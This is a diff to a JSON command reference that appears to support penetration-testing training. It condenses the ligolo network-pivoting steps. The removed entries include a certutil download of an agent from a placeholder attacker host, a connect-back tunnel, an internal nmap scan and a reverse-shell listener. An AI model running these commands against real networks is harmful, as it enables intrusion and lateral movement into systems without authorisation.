@@ -21086,25 +21086,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "sudo ip tuntap add user $USER mode tun ligolo && sudo ip link set ligolo up",
-    "explanation": "Kali side, once: the tun interface the proxy will own"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://<KALI_IP>/agent.exe C:\\Windows\\Temp\\agent.exe",
-    "explanation": "Get the agent onto the host from your web server; the mentors start it with: start C:\\Windows\\Temp\\agent.exe -connect <KALI_IP>:11601 -ignore-cert",
-    "env": "windows"
-   },
-   {
-    "cmd": "session",
-    "explanation": "In the ligolo-proxy console after the agent joins: pick the session, then `start`. Then on Kali: sudo ip route add '<INTERNAL_SUBNET>'/24 dev ligolo"
-   },
-   {
-    "cmd": "nmap -sT -Pn -p 21,22,80,88,135,139,389,443,445,1433,3389,5985,8080 '<INTERNAL_IP>' -oA scans/internal-'<INTERNAL_IP>'",
-    "explanation": "Through the route, no proxychains needed: -sT -Pn because SYN and ping do not cross the tunnel. rustscan.exe on the host is the fast alternative"
-   },
-   {
-    "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444",
-    "explanation": "In the proxy console: a reverse-shell listener on the pivot host so a payload on the internal box can call back to you"
+    "cmd": "sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up",
+    "explanation": "Kali side, once. Then in the proxy console: session, start; then sudo ip route add <INTERNAL_SUBNET>/24 dev ligolo; then nmap -sT -Pn through the route. The full recipe, transfer lines and listener_add are on the Pivoting reference card"
    }
   ],
   "conditional": {
